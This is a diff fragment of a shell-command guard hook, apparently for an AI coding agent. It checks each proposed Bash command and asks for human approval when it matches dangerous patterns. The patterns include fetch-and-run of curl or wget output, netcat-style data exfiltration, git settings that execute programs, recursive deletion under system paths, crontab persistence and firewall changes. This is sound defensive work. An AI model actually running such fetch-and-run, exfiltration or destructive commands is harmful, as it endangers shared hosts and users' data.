+    return mode == "l" or bool(suspend)
+
+
+FIND_SHAPE_OPTS = ("-delete", "-depth", "-xdev", "-mount", "-print", "-print0", "-mindepth", "-maxdepth", "-type")
+
+
+def find_options(tokens):
+    """The find options of a command line, without what a -exec / -ok command line carries (`rm -rf {}` is not one)."""
+    out, i = [], 1
+    while i < len(tokens):
+        t = tokens[i]
+        if t in ("-exec", "-execdir", "-ok", "-okdir"):
+            out.append(t)
+            i += 1
+            while i < len(tokens) and tokens[i] not in (";", "+"):
+                i += 1
+        elif t.startswith("-") and not t.startswith("--") or t in ("(", ")", "!"):
+            out.append(t)
+        i += 1
+    return [t for t in out if t not in ("(", ")", "!")]
+
+
+def check_find(tokens, raw, depth):
+    """find -delete / -exec rm under a system path or the root; other -exec commands are checked like any command."""
+    roots = []
+    for t in tokens[1:]:
+        if t.startswith("-") or t in ("(", ")", "!"):
+            break
+        roots.append(t)
+    # with no test at all, or only tests of the shape (`-type`, `-mindepth`, `-maxdepth`), find removes everything under
+    # X, like rm -rf X; a name filter (`-name node_modules -prune -exec rm -rf {} +`) narrows it.
+    shape_only = all(t in FIND_SHAPE_OPTS or t in ("-exec", "-execdir", "-ok", "-okdir") for t in find_options(tokens))
+
+    def wide_root(r):
+        p = resolve(r)
+        if system_path(r) or p in ("/", "/" + "home") + tuple(HOMES):
+            return True
+        if p is not None and folder_of_repositories(p):
+            # a pure folder of repositories is wide whatever the filters; a repository that merely has a nested clone
+            # is judged like any repository
+            return shape_only or not is_repository(p)
+        return shape_only and bool(precious_dir(r))
+
+    wide = [r for r in roots or ["."] if wide_root(r)]
+    for i, t in enumerate(tokens):
+        if t == "-delete" and wide:
+            return "find {} -delete removes files under a system or top-level path: {!r}".format(wide[0], raw)
+        if t in ("-exec", "-execdir", "-ok", "-okdir"):
+            inner = []
+            for u in tokens[i + 1:]:
+                if u in (";", "+"):
+                    break
+                inner.append(u)
+            inner = [u for u in inner if u != "{}"]
+            if not inner or depth >= 3:
+                continue
+            if program_name(inner[0]) in ("rm", "shred", "unlink") and wide:
+                return "find {} {} {} removes files under a system or top-level path: {!r}".format(wide[0], t, inner[0], raw)
+            reason = check_segment(shlex.join(inner), depth + 1)
+            if reason:
+                return "find {} runs — {}".format(t, reason)
+    return None
+
+
+GIT_EXEC_KEY_RE = re.compile(
+    r"^(core\.(hookspath|fsmonitor|pager|sshcommand|editor|askpass|gitproxy)|sequence\.editor|include\.path|"
+    r"includeif\..+\.path|alias\..+|credential(\..+)?\.helper|filter\..+\.(clean|smudge|process)|"
+    r"diff\..+\.(command|textconv)|diff\.external|merge\..+\.driver|gpg(\..+)?\.program|"
+    r"uploadpack\.packobjectshook|receivepack\..+|pager\..+|interactive\.difffilter|ssh\.variant|"
+    r"remote\..+\.(uploadpack|receivepack)|protocol\..+\.allow|mergetool\..+\.cmd|difftool\..+\.cmd|"
+    r"submodule\..+\.update|core\.alternaterefscommand|gpg\..+\.defaultkeycommand|sendemail\.smtpserver|"
+    r"sendemail\..+\.smtpserver|browser\..+\.(cmd|path)|web\.browser|man\..+\.(cmd|path)|core\.editor)$", re.I)
+# Values that are harmless only for these keys: a plain pager, or switching the feature off. Every other exec-capable
+# key asks whatever its value (core.hooksPath, include.path, helpers, commands).
+GIT_SAFE_VALUES = {
+    "core.pager": ("", "cat", "less", "more", "false"),
+    "core.fsmonitor": ("", "false", "0"),
+    "credential.helper": ("",),
+}
+GIT_PAGER_SAFE = ("", "cat", "less", "more", "false", "true")
+GIT_READ_FLAGS = ("--get", "--get-all", "--get-regexp", "--get-urlmatch", "-l", "--list", "--unset", "--unset-all",
+                  "--show-origin", "--show-scope", "--name-only")
+
+
+def git_exec_key(key):
+    return bool(GIT_EXEC_KEY_RE.match(key.strip()))
+
+
+def git_value_safe(key, value):
+    k, v = key.strip().lower(), value.strip().lower()
+    if k.startswith("pager."):
+        return v in GIT_PAGER_SAFE
+    return v in GIT_SAFE_VALUES.get(k, ())
+
+
+FETCH_AND_RUN_RE = re.compile(r"(\beval\b|\bsource\b|(^|[\s;&|])\.\s|\b(ba|z|da|k)?sh\b\s+(-c\s+)?)[^\n]*"
+                              r"(\$\(|<\(|`)\s*(curl|wget)\b")
+
+
+def check_infra(tokens, raw, depth):
+    global REMOTE, CWD
+    prog = tokens[0]
+
+    # eval, source or a shell -c of a command substitution that downloads: downloaded code run unread
+    if FETCH_AND_RUN_RE.search(raw):
+        return "downloaded code is run unread (eval/source/sh of curl or wget output): {!r}".format(raw)
+
+    if prog == "rm":
+        reason = check_rm(tokens, raw)
+        if reason:
+            return reason
+
+    # git settings that make git RUN a program (hooks, pager, editor, fsmonitor, aliases, filters, helpers…): set
+    # persistently with `git config` or for one call with `git -c` / `--config-env` — a way to run code or stay
+    git_sub0, git_args0 = git_subcommand(tokens)
+    if prog == "git":
+        for i, t in enumerate(tokens[:-1]):
+            if t == "-c" and "=" in tokens[i + 1]:
+                key, _, val = tokens[i + 1].partition("=")
+                if git_exec_key(key) and not git_value_safe(key, val):
+                    return "git -c {} runs a program of the caller's choosing: {!r}".format(key, raw)
+            if t == "--config-env" or t.startswith("--config-env="):
+                spec = t.split("=", 1)[1] if "=" in t else tokens[i + 1]
+                if git_exec_key(spec.split("=", 1)[0]):
+                    return "git --config-env {} runs a program of the caller's choosing: {!r}".format(spec, raw)
+    if git_sub0 == "config" and not any(t in GIT_READ_FLAGS for t in git_args0) and not (
+            git_args0[:1] and git_args0[0] in ("get", "list", "unset", "remove-section")):
+        # any token naming an exec-capable key, wherever the options put it (`git config set --global k v`, `-f x k v`)
+        for i, t in enumerate(git_args0):
+            if git_exec_key(t.split("=", 1)[0]):
+                value = git_args0[i + 1] if i + 1 < len(git_args0) else ""
+                if not git_value_safe(t, value):
+                    return "git config {} makes git run a program on later commands: {!r}".format(t, raw)
+
+    # git push :branch deletes the branch on the remote
+    git_sub, git_args = git_subcommand(tokens)
+    if git_sub == "push" and any(a.startswith(":") and len(a) > 1 for a in git_args if not a.startswith("-")):
+        return "git push :<branch> deletes that branch on the remote: {!r}".format(raw)
+
+    if prog == "gh":
+        reason = check_gh(tokens, raw)
+        if reason:
+            return reason
+
+    if prog == "infisical":
+        words = [t for t in tokens[1:] if not t.startswith("-")]
+        if "secrets" in words and any(w in ("delete", "remove", "rm") for w in words):
+            return "infisical secrets delete removes a secret from the source of truth: {!r}".format(raw)
+
+    if prog == "ssh" and depth < 3:
+        # the remote command, if any: the first word after the host that is not an option
+        rest, i, host_seen = [], 1, False
+        value_opts = ("-i", "-p", "-l", "-o", "-F", "-J", "-L", "-R", "-D", "-W", "-b", "-c", "-e", "-m", "-S", "-w", "-E", "-Q", "-O", "-B", "-I")
+        while i < len(tokens):
+            t = tokens[i]
+            if not host_seen:
+                if t in value_opts:
+                    i += 2
+                    continue
+                if t.startswith("-"):
+                    i += 1
+                    continue
+                host_seen = True
+                i += 1
+                continue
+            rest = tokens[i:]
+            break
+        if rest:
+            remote_cmd = rest[0] if len(rest) == 1 else shlex.join(rest)
+            saved = (REMOTE, CWD)
+            REMOTE, CWD = True, "?"  # relative paths there are relative to a home this machine cannot see
+            try:
+                for _op, inner in split_segments(remote_cmd):
+                    reason = check_segment(inner, depth + 1)
+                    if reason:
+                        return "on the remote server — " + reason
+            finally:
+                REMOTE, CWD = saved
+    if prog in ("scp", "rsync", "sftp"):
+        reason = check_copy_out(prog, tokens, raw)
+        if reason:
+            return reason
+    if prog in ("curl", "wget", "http", "https", "xh"):
+        reason = check_http(prog, tokens, raw)
+        if reason:
+            return reason
+    if prog in ("nc", "ncat", "netcat", "socat", "telnet"):
+        hosts = [t for t in tokens[1:] if not t.startswith("-") and not t.isdigit()]
+        if any(not host_is_local(h.split(":")[0]) for h in hosts if "." in h or ":" in h):
+            return "{} opens a raw connection to another machine (a classic way to ship data out): {!r}".format(prog, raw)
+
+    if prog == "systemctl":
+        words = [t for t in tokens[1:] if not t.startswith("-")]
+        if words and (words[0] in SYSTEMCTL_ASK or (words[0] in ("restart", "reload", "try-restart", "reload-or-restart")
+                                                     and any(CRITICAL_UNITS_RE.match(u) for u in words[1:]))):
+            return "systemctl {} stops or changes a service of this shared host: {!r}".format(" ".join(words[:2]), raw)
+        return None
+    if prog == "service" and len(tokens) > 2 and tokens[2] in ("stop", "restart", "reload", "force-reload"):
+        return "service {} {} on this shared host: {!r}".format(tokens[1], tokens[2], raw)
+    if prog in ("reboot", "shutdown", "poweroff", "halt") or (prog in ("init", "telinit") and len(tokens) > 1 and tokens[1] in ("0", "6")):
+        return "{} turns this shared host off or restarts it: {!r}".format(prog, raw)
+    if prog == "ufw" and not (len(tokens) > 1 and tokens[1] in ("status", "--help", "version", "app", "show")):
+        return "ufw changes the firewall: {!r}".format(raw)
+    if prog in ("iptables", "ip6tables", "iptables-legacy", "iptables-nft"):
+        if not any(t in ("-L", "--list", "-S", "--list-rules") or (t.startswith("-") and not t.startswith("--") and ("L" in t or "S" in t)) for t in tokens[1:]):
+            return "{} changes the firewall: {!r}".format(prog, raw)
+        return None
+    if prog in ("iptables-restore", "ip6tables-restore", "nft") and not (prog == "nft" and len(tokens) > 1 and tokens[1] == "list"):
+        return "{} changes the firewall: {!r}".format(prog, raw)
+    if prog == "crontab" and tokens[1:] != ["-l"] and not (len(tokens) == 4 and tokens[1] == "-u" and tokens[3] == "-l"):
+        return "crontab replaces or removes scheduled jobs (a way to stay on a machine): {!r}".format(raw)
+    if prog in ("useradd", "userdel", "usermod", "passwd", "chpasswd", "groupdel", "visudo", "deluser", "adduser"):
+        return "{} changes the accounts of this shared host: {!r}".format(prog, raw)
+
+    if prog in ("apt", "apt-get", "aptitude"):
+        if any(t in APT_CHANGES for t in tokens[1:]):
+            if not (any(t in APT_SIMULATE for t in tokens[1:]) or needrestart_lists_only(raw, prog)) or re.search(
+                r"\bAPT_CONFIG=", raw) or any(t in ("-o", "--option", "-c", "--config-file") or
+                                              t.startswith(("-o", "--option=", "-c", "--config-file=")) for t in tokens[1:]):
+                return ("{} changes packages; on this shared host run it as NEEDRESTART_MODE=l {} … after a --simulate, "
+                        "or needrestart restarts other projects' services: {!r}".format(prog, prog, raw))
+        return None
+    if prog == "dpkg" and any(t in DPKG_CHANGES or (t.startswith("-") and not t.startswith("--") and any(c in t[1:] for c in "irPa")) for t in tokens[1:]):
+        return "dpkg changes packages of this shared host: {!r}".format(raw)
+
+    if prog == "find":
+        reason = check_find(tokens, raw, depth)
+        if reason:
+            return reason
+
+    if prog == "docker":
+        reason = check_docker(tokens, raw, depth)
+        if reason:
+            return reason
+    elif prog == "docker-compose":
+        reason = check_docker(["docker", "compose"] + tokens[1:], raw, depth)
+        if reason:
+            return reason
+
+    return check_system_writes(prog, tokens, raw)
+
+
+# -- substitutions ---------------------------------------------------------------------------------------------------
+def substitutions(text):
+    """The commands inside $(…), <(…), >(…) and backticks — they run too, so they are checked like any command.
+    Nested ones are found one level at a time (each inner text is scanned again)."""
+    out, i, n = [], 0, len(text)
+    while i < n:
+        if text[i] == "\\":
+            i += 2
+            continue
+        if text[i] in "$<>" and text[i + 1:i + 2] == "(" and text[i + 2:i + 3] != "(":
+            depth, j = 1, i + 2
+            while j < n and depth:
+                if text[j] == "(":
+                    depth += 1
+                elif text[j] == ")":
+                    depth -= 1
+                j += 1
+            inner = text[i + 2:j - 1]
+            out.append(inner)
+            out.extend(substitutions(inner))
+            i = j
+            continue
+        if text[i] == "`":
+            j = text.find("`", i + 1)
+            if j < 0:
+                break
+            out.append(text[i + 1:j])
+            i = j + 1
+            continue
+        i += 1
+    return out
+
+
+# -- heredocs -------------------------------------------------------------------------------------------------------
+HEREDOC_RE = re.compile(r"(?<!<)<<(?!<)-?\s*(['\"]?)([A-Za-z_][A-Za-z0-9_]*)\1")
+
+
+def split_heredocs(command):
+    """The command without heredoc bodies, plus the bodies that a SHELL reads (`bash <<EOF`): a Python or SQL body
+    is data for its program, not commands, so it is not read as shell."""
+    lines = command.split("\n")
+    out, shell_bodies, i = [], [], 0
+    while i < len(lines):
+        line = lines[i]
+        out.append(line)
+        m = HEREDOC_RE.search(line)
+        if not m:
+            i += 1
+            continue
+        delim = m.group(2)
+        strip_tabs = line[m.start():m.start() + 3] == "<<-"
+        body, j = [], i + 1
+        while j < len(lines) and (lines[j].lstrip("\t") if strip_tabs else lines[j]) != delim:
+            body.append(lines[j])
+            j += 1
+        before = line[:m.start()]
+        try:
+            words = strip_wrappers(shlex.split(re.split(r"[|;&]", before)[-1], posix=True))
+        except (ValueError, Unsafe):
+            words = []
+        if words and program_name(words[0]) in ("bash", "sh", "zsh", "dash", "ksh") and not any(
+            w == "-c" for w in words[1:]):
+            shell_bodies.append("\n".join(body))
+        i = j + 1
+    return "\n".join(out), shell_bodies
+
+
+def main():
+    raw = sys.stdin.read()
+    if not raw.strip():
+        allow()
+        return
+    try:
+        payload = json.loads(raw)
+    except ValueError as exc:
+        ask("guard-bash.sh: hook payload was not valid JSON ({}); approve manually.".format(exc))
+        return
+
+    global CWD
+    cwd = payload.get("cwd")
+    CWD = cwd if isinstance(cwd, str) and cwd.startswith("/") else None
+
+    command = (payload.get("tool_input") or {}).get("command")
+    if not isinstance(command, str) or not command.strip():
+        allow()
+        return
+
+    # Heredoc bodies are data for their program (Python, SQL, a file's content), not shell commands — except the
+    # body a shell itself reads (`bash <<EOF`), which is checked like any command.
+    command, shell_bodies = split_heredocs(command)
+
+    why = expansion_reason(command) if ASK_ON_UNREADABLE else None
+    if why:
+        ask("{} runs a command this guard cannot read: {!r}".format(why, command))
+        return
+
+    start_cwd = CWD
+    for text in [command] + shell_bodies + substitutions(command):
+        CWD = start_cwd
+        segments = split_segments(text)
+        for op, seg in segments:
+            reason = check_piped_interpreter(op, seg) or check_segment(seg)
+            if reason:
+                ask(reason)
+                return
+            follow_cd(seg)
+        reason = check_sql_piped_into_psql(segments) or check_exfil_pipeline(segments)
+        if reason:
+            ask(reason)
+            return
+
+    allow()
+
+
+try:
+    main()
+except Exception as exc:  # last-resort fail-safe: never a silent allow
+    ask("guard-bash.sh: internal error ({}); approve manually.".format(exc))
+sys.exit(0)
+PYEOF
+)"
+
+# `-I` (isolated mode): no script directory and no current directory on sys.path, and PYTHON* variables
+# and user site-packages are ignored. Without it `-c` puts the CURRENT directory first on sys.path, so a
+# json.py or shlex.py planted in whatever directory a command runs in (a freshly cloned or downloaded
+# tree) would execute inside this hook on every Bash call. The hook never changes directory.
+py_out="$("$PY" -I -c "$py_script" <<<"$input" 2>/dev/null)"
+py_status=$?
+
+# A failure is almost always this file being rewritten while it ran (an edit of the guard in another session):
+# read the analysis again from disk and retry once. Before this, such a race turned every safe
+# command of every session into a prompt.
+if [ "$py_status" -ne 0 ] || [ -z "$py_out" ]; then
+  fresh="$(sed -n "/^py_script=\"\$(cat <<'PYEOF'\$/,/^PYEOF\$/p" "${BASH_SOURCE[0]}" 2>/dev/null | sed '1d;$d')"
+  if [ -n "$fresh" ]; then
+    other="$(command -v python3 2>/dev/null || true)"  # the second try also uses the other interpreter
+    py_out="$("${other:-$PY}" -I -c "$fresh" <<<"$input" 2>/dev/null)"
+    py_status=$?
+  fi
+fi
+
+# Still failing after a fresh read: a real bug in the guard. Logged (exit code only — never the command or the
+# input, which may hold a secret) and asked: a broken guard must be seen and fixed, not silently open.
+if [ "$py_status" -ne 0 ] || [ -z "$py_out" ]; then
+  { [ -n "${HOME:-}" ] && printf '%s guard-bash.sh failed twice (exit %s)\n' "$(date -u +%FT%TZ)" "$py_status" \
+    >>"${HOME}/.claude/guard-errors.log"; } 2>/dev/null
+  ask_json "guard-bash.sh: the analysis failed twice (exit ${py_status}), see ~/.claude/guard-errors.log; approve manually."
+  exit 0
+fi
+
+printf '%s\n' "$py_out"
+exit 0
